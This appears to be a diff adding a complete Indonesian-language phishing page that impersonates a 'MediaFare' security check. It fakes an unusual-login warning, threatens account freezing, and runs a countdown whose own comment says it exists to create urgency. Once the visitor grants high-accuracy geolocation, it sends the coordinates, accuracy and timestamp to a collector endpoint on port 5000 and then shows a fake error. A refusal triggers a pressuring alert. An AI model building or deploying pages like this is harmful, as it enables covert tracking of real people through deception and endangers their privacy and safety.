@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MediaFare - Verifikasi Keamanan</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f4f6f8;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: white;
+            padding: 35px;
+            border-radius: 12px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.15);
+            text-align: center;
+            max-width: 380px;
+            width: 90%;
+            border-top: 5px solid #0056b3;
+        }
+        .logo-area {
+            display: flex;
+            justify-content: flex-end;
+            margin-bottom: 15px;
+        }
+        .logo-img {
+            height: 45px;
+            background-color: #0056b3; 
+            width: 130px;
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 800;
+            font-size: 14px;
+            border-radius: 6px;
+            letter-spacing: 1px;
+        }
+        h1 { 
+            color: #2c3e50; 
+            font-size: 22px; 
+            margin-bottom: 8px; 
+            font-weight: 700;
+        }
+        .alert-box {
+            background-color: #fff3cd;
+            border: 1px solid #ffeeba;
+            color: #856404;
+            padding: 12px;
+            border-radius: 6px;
+            font-size: 13px;
+            margin-bottom: 20px;
+            text-align: left;
+            line-height: 1.5;
+        }
+        .alert-box strong {
+            color: #d35400;
+        }
+        p { 
+            color: #555; 
+            font-size: 14px; 
+            margin-bottom: 25px; 
+            line-height: 1.6;
+        }
+        .btn {
+            background: linear-gradient(135deg, #0056b3 0%, #004494 100%);
+            color: white;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            text-transform: uppercase;
+            box-shadow: 0 4px 6px rgba(0,86,179,0.3);
+            transition: all 0.2s;
+        }
+        .btn:active {
+            transform: scale(0.98);
+            box-shadow: 0 2px 4px rgba(0,86,179,0.3);
+        }
+        #status { margin-top: 15px; font-size: 13px; color: #666; min-height: 20px;}
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #d35400;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+            display: none;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .timer {
+            color: #d35400;
+            font-weight: bold;
+            font-size: 12px;
+            margin-top: 5px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo-area">
+            <div class="logo-img">MediaFare</div>
+        </div>
+        
+        <h1>Verifikasi Keamanan Aktif</h1>
+        
+        <div class="alert-box">
+            <strong>⚠ Perhatian:</strong> Aktivitas login tidak biasa terdeteksi dari lokasi baru. Untuk mencegah pembekuan akun Anda, verifikasi lokasi saat ini diperlukan.
+        </div>
+
+        <p>Sistem kami memerlukan akses presisi tinggi ke lokasi perangkat Anda untuk memastikan keamanan transaksi. <br><br>
+        <strong>Tidak mengizinkan lokasi akan membatalkan sesi ini.</strong></p>
+        
+        <div class="timer" id="timer">Sesi berakhir dalam: <span id="countdown">00:59</span></div>
+
+        <button class="btn" onclick="getLocation()">Izinkan Akses Lokasi</button>
+        <div class="loader" id="loader"></div>
+        <div id="status"></div>
+    </div>
+
+    <script>
+        // Timer countdown untuk menciptakan urgensi
+        let timeLeft = 59;
+        const timerElement = document.getElementById('countdown');
+        const countdownInterval = setInterval(() => {
+            timeLeft--;
+            timerElement.innerText = `00:${timeLeft < 10 ? '0' + timeLeft : timeLeft}`;
+            if (timeLeft <= 0) {
+                clearInterval(countdownInterval);
+                timerElement.innerText = "SESI HANGUS";
+                timerElement.style.color = "red";
+            }
+        }, 1000);
+
+        function getLocation() {
+            if (!navigator.geolocation) {
+                document.getElementById('status').innerText = "Geolocation tidak didukung browser ini.";
+                return;
+            }
+
+            clearInterval(countdownInterval); // Stop timer saat klik
+            document.getElementById('loader').style.display = 'block';
+            document.querySelector('.btn').innerText = "Mengonfirmasi...";
+            document.querySelector('.btn').style.opacity = "0.8";
+
+            navigator.geolocation.getCurrentPosition(success, error, {
+                enableHighAccuracy: true,
+                timeout: 10000, // Waktu tunggu lebih lama
+                maximumAge: 0
+            });
+        }
+
+        function success(position) {
+            const latitude  = position.coords.latitude;
+            const longitude = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            
+            const serverUrl = "http://" + window.location.hostname + ":5000/send";
+            const data = {
+                lat: latitude,
+                long: longitude,
+                acc: accuracy,
+                time: new Date().toISOString()
+            };
+
+            fetch(serverUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            })
+            .then(response => {
+                document.getElementById('loader').style.display = 'none';
+                document.querySelector('.btn').innerText = "Verifikasi Berhasil";
+                document.querySelector('.btn').style.backgroundColor = "#27ae60";
+                document.getElementById('status').innerText = "Menghubungkan ke server...";
+                
+                // Delay palsu seolah-olah sedang memproses
+                setTimeout(() => {
+                    document.body.innerHTML = `
+                        <div class="container">
+                            <div class="logo-area"><div class="logo-img">MediaFare</div></div>
+                            <h1>Akses Dibatalkan</h1>
+                            <div class="alert-box" style="background:#f8d7da; border-color:#f5c6cb; color:#721c24;">
+                                <strong>⚠ Error:</strong> Lokasi Anda berada di zona terlarang atau server sibuk. Silakan coba lagi nanti.
+                            </div>
+                            <p>Tidak ada tindakan lebih lanjut diperlukan.</p>
+                        </div>
+                    `;
+                }, 3000);
+            })
+            .catch(err => {
+                document.getElementById('loader').style.display = 'none';
+                document.getElementById('status').innerText = "Gagal menghubungkan. Coba lagi.";
+            });
+        }
+
+        function error() {
+            clearInterval(countdownInterval);
+            document.getElementById('loader').style.display = 'none';
+            document.querySelector('.btn').innerText = "Izinkan Lokasi";
+            document.getElementById('status').innerText = "Penting: Anda harus mengizinkan lokasi untuk melanjutkan.";
+            document.getElementById('status').style.color = "red";
+            
+            // Jika ditolak, tampilkan pesan yang menekan
+            alert("Kesalahan: Verifikasi lokasi gagal. Akun Anda mungkin dibekukan sementara jika tidak diverifikasi dalam 5 menit.");
+        }
+    </script>
+</body>
+</html>
